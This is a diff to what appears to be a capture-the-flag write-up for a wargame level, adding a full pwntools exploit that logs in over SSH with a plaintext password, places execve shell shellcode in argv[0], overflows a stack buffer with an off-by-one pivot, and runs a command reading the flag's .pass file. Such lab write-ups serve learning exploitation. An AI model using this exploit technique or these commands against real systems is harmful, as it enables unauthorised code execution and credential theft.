@@ -52,16 +52,31 @@ SC_ADDR = 0x7fffffffefb9    # stack address of argv[0] (measured with ASLR off +
 
 ## 4. Exploit
 
+Delivery is **pwntools + SSH, single-shot**. pwntools lets us pass arbitrary bytes as
+`argv[0]` via `shell.process([SC], executable=...)`, with `env={}` to reproduce the
+layout `SC_ADDR` was measured under.
+
 ```python
-# Spray the shellcode address 8x over the saved-rbp/return region + 1 pad byte + gets terminator
-OVERFLOW = p64(SC_ADDR) * 8 + bytes([0x78]) + b"\n"
-# argv[0] = shellcode, point executable at the real binary, env={} to reproduce the measured env
-deliver(OVERFLOW, argv=[SC], executable=TARGET, env={})
+import time
+from pwn import *
+context.clear(arch='amd64', os='linux')
+
+SC = bytes.fromhex("31f656...0f05")    # execve("/bin//sh", ["/bin//sh","-p"], NULL)
+SC_ADDR, PIVOT = 0x7fffffffefb9, 0x78  # argv[0] stack addr (measured) + off-by-one byte
+
+shell = ssh(host='localhost', user='level02', port=4242,
+            password='3309s5bx9kagi0z0qt0erxvivievlh86')
+io = shell.process([SC], executable='/home/level02/dixie', env={})   # argv[0] = shellcode
+
+io.send(p64(SC_ADDR)*8 + bytes([PIVOT]))   # 65B: spray SC_ADDR over saved-rbp/ret + pivot byte
+time.sleep(0.5)                            # let the shell come up
+io.sendline(b'cat /home/flag02/.pass; exit')
+print(io.recvall(timeout=5).decode(errors='replace'))
 ```
 
 - On `leave; ret`, `pop rbp` consumes one `SC_ADDR` and `ret` jumps to the next → runs the `argv[0]` shellcode on the stack.
-- The 8x spray overwrites the return slot even without knowing the exact offset.
-- Once the shell is up, wait `SEP_DELAY` (0.5s) then feed `id; cat /home/flag02/.pass; echo ===DONE===; exit` (avoids `gets` read-ahead).
+- The 8× spray overwrites the return slot even without knowing the exact offset.
+- `SC_ADDR` is env-dependent; if it shifts, re-measure under the same `env={}` + argv.
 
 **Result:**
 ```
